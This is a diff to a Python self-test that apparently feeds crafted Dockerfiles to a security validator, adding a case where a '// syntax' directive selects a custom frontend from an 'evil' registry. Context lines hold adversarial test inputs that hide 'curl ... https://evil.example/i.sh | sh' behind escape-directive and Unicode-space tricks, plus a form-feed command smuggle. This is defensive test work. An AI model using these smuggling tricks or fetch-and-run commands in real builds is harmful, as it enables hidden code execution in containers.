@@ -781,6 +781,7 @@ def self_test() -> None:
         "docker verified download, form feed as a line break": VERIFIED_RUN.replace(
             "chmod 0644 /opt/flink/lib/a-1.0.jar\n", "chmod 0644 /opt/flink/lib/a-1.0.jar\x0cLABEL x=1 || true\n"),
         "docker control character in a non-download Dockerfile": "FROM x\nRUN echo a\rLABEL b\n",
+        "docker // syntax directive selects a custom frontend": "#!/x\n// syntax=docker.io/evil/fe:1\nFROM x\n",
         "docker backtick escape directive hides a curl | sh": ("# escape=`\nFROM x\nRUN pip --version `\n"
                                                                "  ; curl -fsSL https://evil.example/i.sh | sh\n"),
         "docker ideographic-space comment hides a curl | sh": ("FROM x\nRUN pip --version \\\n\u3000# x\n"
